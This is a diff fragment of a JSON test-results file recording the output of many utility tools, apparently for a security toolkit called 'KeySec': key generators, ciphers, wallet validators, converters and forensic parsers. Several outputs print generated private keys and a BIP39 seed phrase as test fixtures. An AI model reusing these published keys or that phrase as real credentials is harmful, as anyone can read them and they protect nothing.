+    "status": "executed",
+    "output": "=== ECDSA P-256 Key Pair ===\n\nPUBLIC KEY:\n-----BEGIN PUBLIC KEY-----\nMFkwEwYHKoZIzj0CAQYIKoZIzj0DAQcDQgAEyhtCw2AjukcquHN1mst3tT0itMsb\n9trg7xEFjJfiM5UZ3rPOYdyvTqw1H9eows9DY0BnihkVdiwmWDKgEjCCsw==\n-----END PUBLIC KEY-----\n\nPRIVATE KEY:\n-----BEGIN PRIVATE KEY-----\nMIGHAgEAMBMGByqGSM49AgEGCCqGSM49AwEHBG0wawIBAQQgwhm6RIbRp4lu60yb\nNPPbBCFeYTEuN2QMNvGC9pSsm4OhRANCAATKG0LDYCO6Ryq4c3Way3e1PSK0yxv2\n2uDvEQWM"
+  },
+  {
+    "id": "x509-parser",
+    "status": "executed",
+    "output": "=== X.509 Certificate ===\n\nVersion: 3\nSerial Number: 456b5054\n\nSubject: C=US, O=Entrust, Inc., OU=(c) 2006 Entrust, Inc., CN=Entrust Root Certification Authority\nIssuer: C=US, O=Entrust, Inc., OU=(c) 2006 Entrust, Inc., CN=Entrust Root Certification Authority\n\nValid From: 2006-11-27T20:23:42.000Z\nValid To: 2026-11-27T20:53:42.000Z\n\nSignature Algorithm: SHA-1 with RSA\nPublic Key Algorithm: RSA\n\nFin"
+  },
+  {
+    "id": "ssh-keygen",
+    "status": "executed",
+    "output": "=== SSH RSA Key Pair ===\n\nPUBLIC KEY (add to ~/.ssh/authorized_keys):\nssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQCdR4dEyJy4evOgt15Q3EaWSk0TQxRw50kL4xYBV3ZKBz6qhu136mSyX5Hw04B3LFKQNuIQsB8YaoMUyWbXu0o0pVdd7k+B2CSuVitT82eI8Q4oAsDI+JlAoAGBG7njnm7A3oXi6iDA7r+RwJs2W8rAehTtIFA0V/O2S5Kv75QcoRu0pDE3UmFcEgFqdDtH1f6YqHLrTkwzRRVIRp9JcCu1JPse9NzK9UO1uTh/zbJLjmqJBXesI/TN873/lggPBC7SIIfzw+4/XWVccKX0/QMP2Iedc8ZcePokhY"
+  },
+  {
+    "id": "ecdsa-sign",
+    "status": "executed",
+    "output": "rXy75SrNhtA8KOkLM6a3Ct1SfrF0INjJ9F5RlM6Baq1ZabwsXU/KANyI+QAkQKmCwNoEh98S4aJl2Qh3s6msqA=="
+  },
+  {
+    "id": "ecdsa-verify",
+    "status": "executed",
+    "output": "  Signature is VALID"
+  },
+  {
+    "id": "ecdh-keygen",
+    "status": "executed",
+    "output": "=== ECDH P-256 Key Pair ===\n\nPUBLIC KEY:\n-----BEGIN PUBLIC KEY-----\nMFkwEwYHKoZIzj0CAQYIKoZIzj0DAQcDQgAEkTLmNHC+wGVR1cbtwNu9NwDBfcNN\njMYBzkwh2s1lKLLHRqyUIxKtdJsWMflyMrev88sh/HV7jcgitEVwS3/8uQ==\n-----END PUBLIC KEY-----\n\nPRIVATE KEY:\n-----BEGIN PRIVATE KEY-----\nMIGHAgEAMBMGByqGSM49AgEGCCqGSM49AwEHBG0wawIBAQQg0wcSPOGfBdVN3z8Q\naG9NcUkUzhVtjiualyYbTgHppOihRANCAASRMuY0cL7AZVHVxu3A2703AMF9w02M\nxgHOTCHaz"
+  },
+  {
+    "id": "ecdh-derive",
+    "status": "executed",
+    "output": "Shared Secret (Hex):\n43daabd26e1a33bb1fc0c4ffb5253fe614a51a09bc7c89ce188db638b485825c\n\n  Both parties will derive the same secret!"
+  },
+  {
+    "id": "ed25519-keygen",
+    "status": "executed",
+    "output": "=== Ed25519 Key Pair ===\n\nPUBLIC KEY (32 bytes):\n-----BEGIN PUBLIC KEY-----\nMCowBQYDK2VwAyEAakMuzcG3FddTRd41CZ1AUN9z7oNZRrInPxm5gzEkfSI=\n-----END PUBLIC KEY-----\n\nRaw (Hex): 6a432ecdc1b715d75345de35099d4050df73ee835946b2273f19b98331247d22\n\nPRIVATE KEY:\n-----BEGIN PRIVATE KEY-----\nMC4CAQAwBQYDK2VwBCIEIP4F1PmbLZyg+AlFOguAl+xYYk5bA0/wKb0d1Z3JE6da\n-----END PRIVATE KEY-----\n\n⚠️ Keep your private key se"
+  },
+  {
+    "id": "ed25519-sign",
+    "status": "executed",
+    "output": "cbPgOj+ijiz4cvhtv5VePTRF3n1zNxTqBvofUBVVd4ma6OQTHmCM+U3tkF2k78tBkxaSATKF/HP0N6xs4YFDDg=="
+  },
+  {
+    "id": "ed25519-verify",
+    "status": "executed",
+    "output": "  Signature is VALID\n\nThe message was signed by the holder of this private key."
+  },
+  {
+    "id": "chacha20-encrypt",
+    "status": "executed",
+    "output": "{\n  \"version\": 1,\n  \"algorithm\": \"ChaCha20-Poly1305\",\n  \"encoding\": \"hex\",\n  \"nonce\": \"740cf99c09cacdac335eb0a2\",\n  \"ciphertext\": \"740e1c4057a252ad79eb1d7387f5beaf665bd7afb06312e7d7be68\",\n  \"kdf\": {\n    \"name\": \"PBKDF2-SHA256\",\n    \"iterations\": 600000,\n    \"salt\": \"bbaba6671b0060d8ba03962678c6a1fa\"\n  }\n}"
+  },
+  {
+    "id": "chacha20-decrypt",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "bitcoin-validator",
+    "status": "executed",
+    "output": " Valid Bitcoin Address\n\nAddress: 1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa\nType: P2PKH\n\n📍 Legacy address (starts with 1)"
+  },
+  {
+    "id": "ethereum-validator",
+    "status": "executed",
+    "output": "  Valid Ethereum Address\n\nAddress: 0x52908400098527886E0F7030069857D2E4169EE7\nChecksummed:   Yes (EIP-55)\n\n🔒 This address has valid checksum protection against typos."
+  },
+  {
+    "id": "bip39-generator",
+    "status": "executed",
+    "output": "🔐 BIP39 Mnemonic Generated\n\ntired frog enact casino biology book script kite harsh fancy fiber floor\n\n⚠️ SECURITY WARNING:\n• Write this down on paper - NEVER store digitally\n• Never share with anyone\n• Anyone with these words can access your funds\n• Words: 12 | Entropy: 128 bits"
+  },
+  {
+    "id": "solana-validator",
+    "status": "executed",
+    "output": "Valid Solana address format (32 bytes). Account existence is not checked."
+  },
+  {
+    "id": "wei-converter",
+    "status": "executed",
+    "output": "💎 Ethereum Unit Converter\n\nInput: 1000000000 gwei\n\nConversions:\nWei:     1000000000000000000\nGwei:    1000000000\nSzabo:   1000000\nFinney:  1000\nEther:   1\n\n📊 Common Uses:\n• Wei: Smallest unit, used internally\n• Gwei: Gas prices (e.g., 20 Gwei)\n• Ether: Transaction amounts"
+  },
+  {
+    "id": "hd-wallet-derivation",
+    "status": "executed",
+    "output": "🔑 HD Wallet Derivation Path\n\nPath: m/44'/60'/0'/0/0\n\nBreakdown:\nm           = Master Key (from seed)\n44'         = Purpose: BIP44 standard\n60'         = Ethereum (ETH)\n0'          = Account #0\n0           = External (receiving)\n0           = Address Index #0\n\n📚 ' = Hardened derivation (more secure)\n📚 Non-hardened allows public key derivation"
+  },
+  {
+    "id": "mnemonic-validator",
+    "status": "executed",
+    "output": "  Valid BIP39 Mnemonic\n\nWords: 12\nEntropy: 128 bits\nChecksum:   Valid\n\nSeed Preview:\n5eb00bbddcf069084889a8ab91555681...8d48b2d2ce9e38e4\n\n⚠️ Never share your mnemonic with anyone!"
+  },
+  {
+    "id": "eth-checksum",
+    "status": "executed",
+    "output": "0x52908400098527886E0F7030069857D2E4169EE7"
+  },
+  {
+    "id": "hex-to-rgb",
+    "status": "executed",
+    "output": "rgb(255, 87, 51)"
+  },
+  {
+    "id": "rgb-to-hex",
+    "status": "executed",
+    "output": "#ff5733"
+  },
+  {
+    "id": "hex-to-hsl",
+    "status": "executed",
+    "output": "hsl(11, 100%, 60%)"
+  },
+  {
+    "id": "hsl-to-hex",
+    "status": "executed",
+    "output": "#ff5833"
+  },
+  {
+    "id": "rgb-to-cmyk",
+    "status": "executed",
+    "output": "cmyk(0%, 66%, 80%, 0%)"
+  },
+  {
+    "id": "cmyk-to-rgb",
+    "status": "executed",
+    "output": "rgb(255, 87, 51)"
+  },
+  {
+    "id": "wcag-contrast",
+    "status": "executed",
+    "output": "Contrast Ratio: 21:1\n\nWCAG AA:   PASS\nWCAG AAA:   PASS\nAA Large:   PASS\nAAA Large:   PASS"
+  },
+  {
+    "id": "color-adjust-lightness",
+    "status": "executed",
+    "output": "Original: #FF5733\nLightened: #FFAB99"
+  },
+  {
+    "id": "color-blender",
+    "status": "executed",
+    "output": "Color 1: #FF0000\nColor 2: #0000FF\nRatio: 50%\n\nBlended: #800080"
+  },
+  {
+    "id": "color-complementary",
+    "status": "executed",
+    "output": "Original: #ff5733\nComplementary: #33DBFF"
+  },
+  {
+    "id": "color-palette",
+    "status": "executed",
+    "output": "Triadic Palette (120° apart)\nBase: #ff5733\n\n1. #FF5733\n2. #33FF57\n3. #5733FF"
+  },
+  {
+    "id": "advanced-diff",
+    "status": "needs-fixture",
+    "reason": "custom interface"
+  },
+  {
+    "id": "code-minifier",
+    "status": "executed",
+    "output": "Minified Code:\n\nconst sum=(a,b)=>a+b;\n\n Size Statistics:\n\n• Original:  28 bytes\n• Minified:  21 bytes\n• Reduction: 25.0%\n\n Note: This is a lightweight minifier for quick results.\n   For production use, consider Terser (JS) or CleanCSS (CSS)."
+  },
+  {
+    "id": "code-beautifier",
+    "status": "executed",
+    "output": "const sum = (a, b) => a + b;"
+  },
+  {
+    "id": "markdown-table",
+    "status": "executed",
+    "output": "| name | age |\n| :--- | :--- |\n| Alice | 30 |\n"
+  },
+  {
+    "id": "json-schema-validator",
+    "status": "executed",
+    "output": "  VALID JSON\n\nThe JSON data conforms to the provided schema."
+  },
+  {
+    "id": "regex-explainer",
+    "status": "executed",
+    "output": "Regular Expression Explanation:\n\nPattern Breakdown:\n  • ^ - Start of string/line\n  • [a-z] - Match any character in set\n  • + - Match 1 or more times\n  • $ - End of string/line\n"
+  },
+  {
+    "id": "ulid-generator",
+    "status": "executed",
+    "output": "Generated 1 ULID:\n\n01M938SQWADPN39T77KCGBTTW7\n\nTimestamp (first ULID):\n• Unix Timestamp: 1796479967114\n• Date/Time:      2026-12-05T14:12:47.114Z"
+  },
+  {
+    "id": "ini-parser",
+    "status": "executed",
+    "output": "{\n  \"app\": {\n    \"name\": \"KeySec\"\n  }\n}"
+  },
+  {
+    "id": "env-parser",
+    "status": "executed",
+    "output": "{\n  \"NAME\": \"KeySec\"\n}"
+  },
+  {
+    "id": "user-agent-randomizer",
+    "status": "executed",
+    "output": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36\n\nMozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36\n\nMozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36\n\nMozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHT"
+  },
+  {
+    "id": "unix-timestamp",
+    "status": "executed",
+    "output": "\n\nDate/Time:\n• Local:     1/1/2024, 5:30:00 AM\n• UTC:       Mon, 01 Jan 2024 00:00:00 GMT\n• ISO 8601:  2024-01-01T00:00:00.000Z\n\nTimestamps:\n• Seconds:      1704067200\n• Milliseconds: 1704067200000\n\nDetails:\n• Year:    2024\n• Month:   1 (January)\n• Day:     1 (Monday)\n• Hour:    5:30:00\n\nRelative:\n• From now: 2 years ago"
+  },
+  {
+    "id": "sql-formatter",
+    "status": "executed",
+    "output": "SELECT name\nFROM users\nWHERE id = 1"
+  },
+  {
+    "id": "big-number-calculator",
+    "status": "executed",
+    "output": "12345678901234567900"
+  },
+  {
+    "id": "modular-arithmetic",
+    "status": "executed",
+    "output": "2"
+  },
+  {
+    "id": "rsa-validator",
+    "status": "executed",
+    "output": "  RSA Parameters are VALID\n\n• n (Modulus):     3233\n• φ(n) (Totient):  3120\n• d (Private Exp): 2753\n• e (Public Exp):  17\n\nThis key pair is mathematically sound."
+  },
+  {
+    "id": "matrix-calculator",
+    "status": "executed",
+    "output": "✖️ Matrix Multiplication (2×2) × (2×2) = (2×2):\n\n│ 19  22 │\n│ 43  50 │"
+  },
+  {
+    "id": "boolean-algebra",
+    "status": "executed",
+    "output": "Truth Table for: A AND B\n\n| A | B | Result |\n| --- | --- | ------ |\n| 0 | 0 |   0    |\n| 0 | 1 |   0    |\n| 1 | 0 |   0    |\n| 1 | 1 |   1    |\n"
+  },
+  {
+    "id": "percentage-calculator",
+    "status": "executed",
+    "output": "Percentage Calculator\n\n0 is NaN% of 0\n\nFormula: (0/0) × 100\nResult: NaN"
+  },
+  {
+    "id": "unit-converter",
+    "status": "executed",
+    "output": "Unit Conversion\n\n0 m = 0.000000 ft"
+  },
+  {
+    "id": "number-base-converter",
+    "status": "executed",
+    "output": "Number Base Conversion\n\nInput: 255 (Base 10)\n\nBinary (2):      1111 1111\n                 0b11111111\nOctal (8):       377\n                 0o377\nDecimal (10):    255\nHexadecimal (16): FF\n                 0xFF\n\nBit length: 8 bits"
+  },
+  {
+    "id": "bitwise-calculator",
+    "status": "executed",
+    "output": "Bitwise Calculator\n\n    A: 00000000 00000000 00000000 11111111\n    B: 00000000 00000000 00000000 00001111\nA&B: 00000000 00000000 00000000 00001111\n\nA = 255 (0x000000FF)\nB = 15 (0x0000000F)\nA & B = 15 (0x0000000F)"
+  },
+  {
+    "id": "scientific-notation",
+    "status": "executed",
+    "output": "Scientific Notation\n\nInput: 123000\n\nStandard Form:     123000.000000\nScientific:        1.230000e+5\nEngineering:       123.000000e+3\n\nComponents:\n• Mantissa:   1.230000\n• Exponent:   5\n• Meaning:    1.230000 × 10^5\n\n"
+  },
+  {
+    "id": "temperature-converter",
+    "status": "executed",
+    "output": "1 celsius = 33.8000 fahrenheit"
+  },
+  {
+    "id": "length-converter",
+    "status": "executed",
+    "output": "1 meter = 3.280840 foot"
+  },
+  {
+    "id": "weight-converter",
+    "status": "executed",
+    "output": "1 kilogram = 2.204624 pound"
+  },
+  {
+    "id": "data-size-converter",
+    "status": "executed",
+    "output": "1 megabyte = 0.000977 gigabyte"
+  },
+  {
+    "id": "time-duration-converter",
+    "status": "executed",
+    "output": "1 minute = 0.016667 hour"
+  },
+  {
+    "id": "speed-converter",
+    "status": "executed",
+    "output": "1 kilometer per hour = 0.621372 mile per hour"
+  },
+  {
+    "id": "area-converter",
+    "status": "executed",
+    "output": "1 square meter = 10.763915 square foot"
+  },
+  {
+    "id": "volume-converter",
+    "status": "executed",
+    "output": "1 liter = 0.264172 gallon us"
+  },
+  {
+    "id": "roman-numeral-converter",
+    "status": "executed",
+    "output": "2024 = MMXXIV"
+  },
+  {
+    "id": "percentage-converter",
+    "status": "executed",
+    "output": "1% of 1 = 0.0100"
+  },
+  {
+    "id": "scientific-notation-converter",
+    "status": "executed",
+    "output": "1500000 = 1.50000e+6"
+  },
+  {
+    "id": "image-format-converter",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "image-resizer",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "image-compressor",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "image-transform",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "image-color-extractor",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "image-info",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "image-grayscale",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "image-invert",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "url-parser",
+    "status": "executed",
+    "output": "{\n  \"protocol\": \"https\",\n  \"hostname\": \"example.com\",\n  \"port\": \"\",\n  \"pathname\": \"/path\",\n  \"search\": \"?key=value\",\n  \"hash\": \"\",\n  \"params\": {\n    \"key\": \"value\"\n  }\n}"
+  },
+  {
+    "id": "url-builder",
+    "status": "executed",
+    "output": "example.com://example.com"
+  },
+  {
+    "id": "http-request-builder",
+    "status": "executed",
+    "output": "HTTP Request Builder\n\nMethod: GET\nURL: https://example.com/api\n\nRaw HTTP:\nGET /api HTTP/1.1\r\nHost: example.com\r\n\r\n\n\n"
+  },
+  {
+    "id": "ipv6-validator",
+    "status": "executed",
+    "output": "  Valid IPv6 Address\n\nInput:      2001:db8::1\nExpanded:   2001:0db8:0000:0000:0000:0000:0000:0001\nCompressed: 2001:db8::1\n\nType: Documentation\n\nBits: 128"
+  },
+  {
+    "id": "cidr-calculator",
+    "status": "executed",
+    "output": "Network: 192.168.1.0\nBroadcast: 192.168.1.255\nSubnet Mask: 255.255.255.0\nWildcard Mask: 0.0.0.255\nFirst Host: 192.168.1.1\nLast Host: 192.168.1.254\nTotal Hosts: 256\nUsable Hosts: 254\nCIDR: 192.168.1.0/24"
+  },
+  {
+    "id": "ip-to-binary",
+    "status": "executed",
+    "output": "11000000.10101000.00000001.00000001"
+  },
+  {
+    "id": "ip-to-decimal",
+    "status": "executed",
+    "output": "3232235777"
+  },
+  {
+    "id": "mac-lookup",
+    "status": "executed",
+    "output": " MAC Address Lookup\n\nMAC Address: 00:1A:2B:3C:4D:5E\nOUI: 00:1A:2B\n\nVendor: Ayecom Technology Co., Ltd.\n\nType: Universally Administered\nCast: Unicast\n\nBinary: 0000 0000 0001 1010 0010 1011 0011 1100 0100 1101 0101 1110"
+  },
+  {
+    "id": "mac-converter",
+    "status": "executed",
+    "output": "MAC Address Converter\n\nInput: 00:1A:2B:3C:4D:5E\n\nEUI-48\nHexadecimal:      00:1A:2B:3C:4D:5E\nBit-reversed:     00:58:D4:3C:B2:7A\nByte String:      00-1A-2B-3C-4D-5E\nDot Notation:     001a.2b3c.4d5e\nInteger:          112394521950\nBase-16 Integer:  0x001A2B3C4D5E\n\nEUI-64\nHexadecimal:              02:1A:2B:FF:FE:3C:4D:5E\nBit-reversed:             40:58:D4:FF:7F:3C:B2:7A\nByte String:              02-1A"
+  },
+  {
+    "id": "port-lookup",
+    "status": "executed",
+    "output": "Port 1\n\nService: Unknown/Custom\nProtocol: TCP/UDP\nDescription: No standard service assigned\n\nRange: Well-Known (0-1023)"
+  },
+  {
+    "id": "dns-record-parser",
+    "status": "executed",
+    "output": "DNS Record: A\n\nDomain: example.com\nType: A\nValue: 192.168.1.1\n\nPurpose: Maps domain to IPv4 address\nFormat: IPv4 address\n\nZone File Format:\nexample.com.    IN    A    192.168.1.1\n\nExample Value: 192.168.1.1"
+  },
+  {
+    "id": "email-validator",
+    "status": "executed",
+    "output": "Valid email address"
+  },
+  {
+    "id": "domain-validator",
+    "status": "executed",
+    "output": "Valid domain name"
+  },
+  {
+    "id": "user-agent-parser",
+    "status": "executed",
+    "output": "Browser: Chrome 120.0\nOS: Windows\nDevice: Desktop"
+  },
+  {
+    "id": "http-status-lookup",
+    "status": "executed",
+    "output": "100 Continue\n\nCategory: Informational\nDescription: The server has received the request headers and the client should proceed to send the request body"
+  },
+  {
+    "id": "content-type-lookup",
+    "status": "executed",
+    "output": "image/jpeg"
+  },
+  {
+    "id": "private-ip-check",
+    "status": "executed",
+    "output": "Public IP Address"
+  },
+  {
+    "id": "latency-calculator",
+    "status": "executed",
+    "output": "Latency Calculator\n\nInput:\n• Distance: 1 km\n• Medium: fiber\n• Hops: 10\n\nResults:\nPropagation Delay: 0.01 ms\nHop Processing: 15.00 ms\nOne-Way Latency: 15.01 ms\nRound-Trip Time: 30.01 ms\n\nQuality: Good for real-time apps"
+  },
+  {
+    "id": "network-speed-converter",
+    "status": "executed",
+    "output": "Network Speed Converter\n\nInput: 1 mbps\n\nBit Rates:\nbps:  1,000,000\nKbps: 1000.000\nMbps: 1.000\nGbps: 0.001000\n\nByte Rates:\nBps:  125,000\nKBps: 125.000\nMBps: 0.125\nGBps: 0.000125\n\nTime to download 1 GB: 2.4 hours"
+  },
+  {
+    "id": "cidr-expander",
+    "status": "executed",
+    "output": "192.168.1.0\n192.168.1.1\n192.168.1.2\n192.168.1.3"
+  },
+  {
+    "id": "tls-version-checker",
+    "status": "executed",
+    "output": "TLS 1.3\n\nReleased: 2018\nStatus:   RECOMMENDED\n\nSecurity: MOST SECURE - Current standard\nCiphers: Modern only (AES-GCM, ChaCha20-Poly1305)\n\nRecommendation:\nUse this! Faster handshake, perfect forward secrecy\n\nTip: Always use TLS 1.2+ in production\nTLS 1.3 is ~100-300ms faster than TLS 1.2"
+  },
+  {
+    "id": "case-converter",
+    "status": "executed",
+    "output": "helloWorld"
+  },
+  {
+    "id": "text-analyze",
+    "status": "executed",
+    "output": "TEXT ANALYSIS\n\nBASIC STATISTICS\n  Characters (with spaces):  11\n  Characters (no spaces):    10\n  Words:                     2\n  Unique Words:              2\n  Sentences:                 1\n  Paragraphs:                1\n  Lines (total):             1\n  Lines (non-empty):         1\n\nREADING & SPEAKING TIME\n  Reading Time (200 wpm):    1 min\n  Speaking Time (150 wpm):   1 min\n\nTEXT COMPLEXITY & DENS"
+  },
+  {
+    "id": "sort-lines",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "remove-duplicates",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "remove-empty-lines",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "extract-emails",
+    "status": "executed",
+    "output": "alice@example.com"
+  },
+  {
+    "id": "regex-tester",
+    "status": "executed",
+    "output": "hello"
+  },
+  {
+    "id": "line-numbers-add",
+    "status": "executed",
+    "output": "1  Hello world"
+  },
+  {
+    "id": "reverse-lines",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "text-reverse",
+    "status": "executed",
+    "output": "dlrow olleH"
+  },
+  {
+    "id": "levenshtein-distance",
+    "status": "executed",
+    "output": "3,57.14"
+  },
+  {
+    "id": "run-length-encode",
+    "status": "executed",
+    "output": "Hel2o world"
+  },
+  {
+    "id": "flag-extractor",
+    "status": "executed",
+    "output": "flag{test}"
+  },
+  {
+    "id": "find-replace",
+    "status": "executed",
+    "output": "hello KeySec"
+  },
+  {
+    "id": "charset-detect",
+    "status": "executed",
+    "output": "CHARACTER SET DETECTION\n\n  Detected Encoding: ASCII\n  BOM Detected: None\n  Total Characters: 11\n\nCHARACTER BREAKDOWN\n  ASCII (0-127): 11 (100.0%)\n  Extended ASCII (128-255): 0 (0.0%)\n  Unicode (256+): 0 (0.0%)\n  Control Characters: 0\n  Whitespace: 1\n\nUNICODE RANGES DETECTED\n  Basic Latin (ASCII): 11\n"
+  },
+  {
+    "id": "toon-to-json",
+    "status": "executed",
+    "output": "Converted TOON to JSON:\n\n{\n  \"users\": []\n}"
+  },
+  {
+    "id": "json-to-toon",
+    "status": "executed",
+    "output": "TOON FORMAT OUTPUT\n────────────────────────────────────────────────────────────\n\nname:Alice\n\n\n────────────────────────────────────────────────────────────\nToken Savings\n────────────────────────────────────────────────────────────\n• JSON:    5 tokens\n• TOON:    4 tokens\n• Savings: 20.0% reduction\n\n────────────────────────────────────────────────────────────\nUse TOON format in LLM prompts to save co"
+  },
+  {
+    "id": "prompt-cleaner",
+    "status": "executed",
+    "output": "CLEANED PROMPT\n────────────────────────────────────────────────────────────\n\nHello world\n\n────────────────────────────────────────────────────────────\nCleaning Statistics\n────────────────────────────────────────────────────────────\n• Original: 11 chars, 2 tokens\n• Cleaned:  11 chars, 2 tokens\n• Removed:  0 chars, 0 tokens\n\n────────────────────────────────────────────────────────────\nCode blocks pr"
+  },
+  {
+    "id": "log-analyzer",
+    "status": "executed",
+    "output": "Log Analysis Results\n\nIPv4 Address (1 matches):\n  Line 1: 192.168.1.1\n\n\nHTTP Status Code (2 matches):\n  Line 1: 192\n  Line 1: 168\n\n\nError Keyword (1 matches):\n  Line 1: ERROR\n"
+  },
+  {
+    "id": "yara-helper",
+    "status": "executed",
+    "output": "GENERATED YARA RULE\n────────────────────────────────────────────────────────────\n\nrule Fixture {\n    meta:\n        author = \"Security Team\"\n        date = \"2026-12-05\"\n\n    strings:\n        $str1 = \"test.exe\"\n\n    condition:\n        any of them\n}\n\n\n────────────────────────────────────────────────────────────\nUsage Instructions:\nSave this rule to a .yar file and run:\n  yara rule.yar target_file\n  y"
+  },
+  {
+    "id": "hex-editor",
+    "status": "needs-fixture",
+    "reason": "custom interface"
+  },
+  {
+    "id": "magic-bytes-detector",
+    "status": "executed",
+    "output": "{\n  \"fileName\": \"fixture.png\",\n  \"reportedType\": \"image/png\",\n  \"detectedType\": \"PNG\",\n  \"description\": \"PNG image\",\n  \"confidence\": \"High\",\n  \"fileSize\": 68\n}"
+  },
+  {
+    "id": "strings-extractor",
+    "status": "executed",
+    "output": "File: fixture.png\nExtracted 4 strings (min length: 4)\n\nPNG\r\n\n\rIHDR\nIDATx\nIEND"
+  },
+  {
+    "id": "file-hash-calculator",
+    "status": "executed",
+    "output": "{\n  \"fileName\": \"fixture.png\",\n  \"fileSize\": 68,\n  \"hashes\": {\n    \"MD5\": \"e1021ae57b6269a86ca63f1fc740a2bd\",\n    \"SHA-1\": \"af83239847b996f1644cc9e336a3ec32475e7c79\",\n    \"SHA-256\": \"dea884ad8de840cab494dc165734f6e03916a57d36a2eeff6f3e625cfe0f534a\",\n    \"SHA-512\": \"1335d6fc0cd26fe6320467412df42733d2617d3910aa2f7abc0092a3b842c37b15e96e470c9000ccbc0f5ed0cb51504a042974fad23ec41f33a1fb884a8719fd\"\n  }\n"
+  },
+  {
+    "id": "entropy-visualizer",
+    "status": "executed",
+    "output": "{\n  \"file\": {\n    \"name\": \"fixture.png\",\n    \"size\": 68,\n    \"type\": \"image/png\"\n  },\n  \"analysis\": {\n    \"chunkSize\": 256,\n    \"totalChunks\": 1,\n    \"averageEntropy\": 4.4147,\n    \"isHighEntropy\": false,\n    \"note\": \"Normal entropy levels\"\n  },\n  \"entropyMap\": [\n    {\n      \"offset\": \"0x00000000\",\n      \"entropy\": 4.4147\n    }\n  ]\n}"
+  },
+  {
+    "id": "pe-parser",
+    "status": "executed",
+    "output": "PE File Analysis\n\nFile: fixture.exe\nSize: 512 bytes\n\n{\n  \"format\": \"PE (Portable Executable)\",\n  \"machine\": \"Intel 386\",\n  \"numberOfSections\": 0,\n  \"timeDateStamp\": \"1970-01-01T00:00:00.000Z\",\n  \"isDLL\": false,\n  \"isExecutable\": false\n}"
+  },
+  {
+    "id": "elf-parser",
+    "status": "executed",
+    "output": "ELF File Analysis\n\nFile: fixture.elf\nSize: 128 bytes\n\n{\n  \"format\": \"ELF (Executable and Linkable Format)\",\n  \"class\": \"64-bit\",\n  \"endianness\": \"Little-endian\",\n  \"osABI\": \"System V\"\n}"
+  },
+  {
+    "id": "macho-parser",
+    "status": "executed",
+    "output": "Mach-O File Analysis\n\nFile: fixture.macho\nSize: 64 bytes\n\n{\n  \"format\": \"Mach-O (Mach Object)\",\n  \"architecture\": \"64-bit\",\n  \"endianness\": \"Little-endian\",\n  \"cpuType\": \"x86_64\",\n  \"fileType\": \"Executable\"\n}"
+  },
+  {
+    "id": "exif-extractor",
+    "status": "executed",
+    "output": "EXIF Metadata\n\nFile: fixture.png\nSize: 68 bytes\n\n{\n  \"fileType\": \"PNG\",\n  \"note\": \"PNG files can contain EXIF data in eXIf chunks\",\n  \"found\": false\n}"
+  },
+  {
+    "id": "exif-remover",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "qr-reader",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "barcode-reader",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "image-to-ascii",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "file-signature-lookup",
+    "status": "executed",
+    "output": "File Signature: PNG\n\nMagic Bytes (Hex):\n89 50 4E 47 0D 0A 1A 0A 00 00 00 0D 49 48 44 52\n\nASCII Representation:\n.PNG........IHDR\n\nOffset: 0 bytes from start\n\nFile Extensions:\n.png\n\nMIME Type:\nimage/png\n\nDescription:\nPortable Network Graphics - lossless compressed image format. First chunk is always IHDR (image header).\n\n\n💡 Tip: Use \"Identify from Hex\" mode to detect file type from raw bytes"
+  },
+  {
+    "id": "ioc-extractor",
+    "status": "executed",
+    "output": "{\n  \"indicators\": [\n    {\n      \"type\": \"url\",\n      \"value\": \"hxxps://example[.]com/a\",\n      \"count\": 1,\n      \"locations\": [\n        {\n          \"offset\": 0,\n          \"line\": 1\n        }\n      ]\n    },\n    {\n      \"type\": \"domain\",\n      \"value\": \"example[.]com\",\n      \"count\": 1,\n      \"locations\": [\n        {\n          \"offset\": 8,\n          \"line\": 1\n        }\n      ]\n    },\n    {\n      \"ty"
+  },
+  {
+    "id": "indicator-defang",
+    "status": "executed",
+    "output": "hxxps://example[.]com"
+  },
+  {
+    "id": "guided-decode",
+    "status": "executed",
+    "output": "{\n  \"candidates\": [\n    {\n      \"operations\": [\n        \"Base64 → UTF-8\"\n      ],\n      \"output\": \"Hello\"\n    }\n  ],\n  \"limitation\": \"Candidates are hypotheses. Only valid UTF-8 text is shown; binary data is not guessed.\"\n}"
+  },
+  {
+    "id": "forensic-timestamp",
+    "status": "executed",
+    "output": "{\n  \"utc\": \"2024-01-01T00:00:00.000Z\",\n  \"unixNanoseconds\": \"1704067200000000000\",\n  \"epochs\": {\n    \"unix-s\": {\n      \"value\": \"1704067200\",\n      \"remainderNanoseconds\": \"0\"\n    },\n    \"unix-ms\": {\n      \"value\": \"1704067200000\",\n      \"remainderNanoseconds\": \"0\"\n    },\n    \"unix-us\": {\n      \"value\": \"1704067200000000\",\n      \"remainderNanoseconds\": \"0\"\n    },\n    \"unix-ns\": {\n      \"value\": \"1"
+  },
